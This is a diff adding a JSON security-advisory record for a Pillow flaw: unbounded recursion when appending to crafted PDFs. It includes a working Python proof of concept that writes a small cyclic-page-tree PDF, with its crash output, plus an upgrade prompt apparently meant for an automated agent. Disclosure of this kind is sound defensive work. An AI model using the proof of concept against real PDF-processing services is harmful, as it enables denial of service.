@@ -1,0 +1,75 @@
+{
+  "id": "GHSA-p4wg-p73j-c528",
+  "osv_id": "GHSA-p4wg-p73j-c528",
+  "aliases": [
+    "BIT-pillow-2026-112895",
+    "CVE-2026-112895"
+  ],
+  "cves": [
+    "CVE-2026-112895"
+  ],
+  "feed_summary": "Pillow: Unbounded recursion parsing a PDF page tree or trailer chain (incomplete fix for CVE-2026-42310)",
+  "feed_details": "### Summary\nWhen an application appends to an existing PDF with `Image.save(..., format=\"PDF\", append=True)`, Pillow parses that file with `PdfParser`. Two recursive parsers have no effective bound. `linearize_page_tree` follows `/Kids` with no visited set or depth limit, so a cyclic or duplicated page tree recurses without end. `read_prev_trailer` rejects only an exactly repeated `/Prev` offset, so a long chain of unique offsets still recurses. The trailer-loop guard added for CVE-2026-42310 does not cover either case.\n\n### Details\n`linearize_page_tree` recurses on `/Kids` with no cycle or depth check:\n\n- `src/PIL/PdfParser.py:1078-1092`\n\n`read_prev_trailer` catches only a repeated offset:\n\n- `src/PIL/PdfParser.py:697-720` (the `processed_offsets` check at `:714-718` is the CVE-2026-42310 fix; a unique-offset chain slips past it)\n\n### PoC\n```python\nfrom PIL import PdfParser\n\n# A page tree whose /Pages nodes reference each other in a cycle (2 -> 3 -> 2).\nobjs = {\n    1: b\"<< /Type /Catalog /Pages 2 0 R >>\",\n    2: b\"<< /Type /Pages /Kids [3 0 R] /Count 1 >>\",\n    3: b\"<< /Type /Pages /Kids [2 0 R] /Count 1 >>\",\n}\nbuf = bytearray(b\"%PDF-1.4\\n\")\noff = {}\nfor oid in (1, 2, 3):\n    off[oid] = len(buf)\n    buf += b\"%d 0 obj\\n\" % oid + objs[oid] + b\"\\nendobj\\n\"\nxref = len(buf)\nbuf += b\"xref\\n0 4\\n0000000000 65535 f \\n\"\nbuf += b\"\".join(b\"%010d 00000 n \\n\" % off[o] for o in (1, 2, 3))\nbuf += b\"trailer\\n<< /Root 1 0 R /Size 4 >>\\nstartxref\\n%d\\n%%%%EOF\\n\" % xref\nopen(\"poc.pdf\", \"wb\").write(buf)\n\nPdfParser.PdfParser(\"poc.pdf\", mode=\"r+b\")   # append=True parses the existing file the same way\n```\n\nRun it:\n```\n$ python 11_poc.py\nRecursionError: maximum recursion depth exceeded\n```\n\nThe 315-byte file triggers the recursion on parse. A duplicated (non-cyclic) `/Kids` tree instead produces super-linear CPU and memory work, and a long unique-offset `/Prev` chain triggers the trailer-side recursion.\n\n### Impact\nA service that appends to user-supplied PDFs, for example a stamping or watermarking pipeline, can be driven into uncaught recursion or heavy CPU and memory use before any image is written. Follow-up to CVE-2026-42310. Since Pillow's policy discourages filing plain Python exceptions as denial of service, lead with the cyclic-tree case, which burns CPU and memory rather than only raising `RecursionError`. The fix is a visited set plus a depth limit in both parsers.",
+  "published": "2026-10-20T20:50:49Z",
+  "modified": "2026-10-26T08:55:38.434240536Z",
+  "severity": "HIGH",
+  "cvss": "CVSS:4.0/AV:N/AC:L/AT:N/PR:N/UI:N/VC:N/VI:N/VA:H/SC:N/SI:N/SA:N",
+  "kev": false,
+  "kev_date_added": null,
+  "affected": [
+    {
+      "ecosystem": "PyPI",
+      "package": "pillow",
+      "layer": "build-and-tooling",
+      "introduced": [
+        "5.1.0"
+      ],
+      "fixed": [
+        "13.0.0"
+      ],
+      "last_affected": [],
+      "purl": "pkg:pypi/pillow"
+    }
+  ],
+  "versions": [
+    "13.0.0",
+    "5.1.0"
+  ],
+  "has_fix": true,
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/python-pillow/Pillow/security/advisories/GHSA-p4wg-p73j-c528"
+    },
+    {
+      "type": "ADVISORY",
+      "url": "https://nvd.nist.gov/vuln/detail/CVE-2026-112895"
+    },
+    {
+      "type": "WEB",
+      "url": "https://github.com/python-pillow/Pillow/commit/e2ae7eacad6de68c37eb28b633a97bebacf2c5bf"
+    },
+    {
+      "type": "PACKAGE",
+      "url": "https://github.com/python-pillow/Pillow"
+    },
+    {
+      "type": "WEB",
+      "url": "https://github.com/python-pillow/Pillow/releases/tag/13.0.0"
+    }
+  ],
+  "source": {
+    "name": "OSV.dev / GitHub Advisory Database",
+    "url": "https://osv.dev/vulnerability/GHSA-p4wg-p73j-c528",
+    "license": "CC-BY-4.0"
+  },
+  "first_seen": "2026-11-29T03:44:10.216855+00:00",
+  "copy": {
+    "headline": "Pillow: Unbounded recursion parsing a PDF page tree or trailer chain (incomplete fix for…",
+    "plain": "A high-severity advisory affects pillow. Fixed in pillow 13.0.0. The source summary below has the details.",
+    "who": "Projects that install pillow from PyPI in an affected version range, directly or through another package.",
+    "urgency": "this-week",
+    "source": "template"
+  },
+  "fix_prompt": "In this project, upgrade the PyPI package pillow to version 13.0.0 or later. Update requirements.txt or pyproject.toml and any lock file, reinstall dependencies, then run the full test suite and the build. Read pillow's release notes between the current version and the target for breaking changes, and change only what the upgrade requires. Advisory: GHSA-p4wg-p73j-c528."
+}
